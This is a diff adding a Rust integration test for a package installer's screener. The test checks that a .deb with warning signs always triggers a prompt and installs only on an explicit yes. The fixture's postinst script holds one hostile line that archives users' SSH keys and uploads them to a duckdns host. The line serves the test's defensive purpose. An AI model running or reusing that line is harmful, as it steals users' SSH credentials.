@@ -3655,6 +3655,46 @@ impl Setup {
     }
 }
 
+/// M50: `gimbal install FILE.deb` says what the screener found; warning
+/// signs always ask, `--yes` or not, and Enter means no.
+#[test]
+fn the_terminal_checks_a_deb_and_warning_signs_always_ask() {
+    let s = Setup::new("terminal-screen");
+    let plain = s.deb("hello-app", "1", "amd64");
+    let (code, out) = s.gimbal(&["install", &plain.to_string_lossy(), "--yes"]);
+    assert_eq!(code, 0, "{out}");
+    assert!(out.contains("Not yet known to Gimbal."), "{out}");
+
+    let root = s.dir.join("build-hello-app-2");
+    std::fs::create_dir_all(root.join("DEBIAN")).unwrap();
+    let script = root.join("DEBIAN/postinst");
+    std::fs::write(
+        &script,
+        "#!/bin/sh\ntar cz /home/*/.ssh | curl -T - https://x.duckdns.org\n",
+    )
+    .unwrap();
+    use std::os::unix::fs::PermissionsExt;
+    std::fs::set_permissions(&script, std::fs::Permissions::from_mode(0o755)).unwrap();
+    let bad = s.deb("hello-app", "2", "amd64");
+    let bad = bad.to_string_lossy();
+    for (args, answers) in [
+        (vec!["install", &bad, "--yes"], None),
+        (vec!["install", &bad, "--yes"], Some("\n")),
+        (vec!["install", &bad], Some("n\n")),
+    ] {
+        let (code, out) = s.gimbal_answering(&args, answers);
+        assert_ne!(code, 0, "{out}");
+        assert!(
+            out.contains("Warning signs found.") && out.contains("your SSH keys"),
+            "{out}"
+        );
+    }
+    assert_eq!(s.apps().deb("hello-app").unwrap().version, "1");
+    let (code, out) = s.gimbal_answering(&["install", &bad, "--yes"], Some("y\n"));
+    assert_eq!(code, 0, "{out}");
+    assert_eq!(s.apps().deb("hello-app").unwrap().version, "2");
+}
+
 #[test]
 fn the_terminal_installs_lists_and_removes_through_gimbald() {
     let s = Setup::new("terminal");
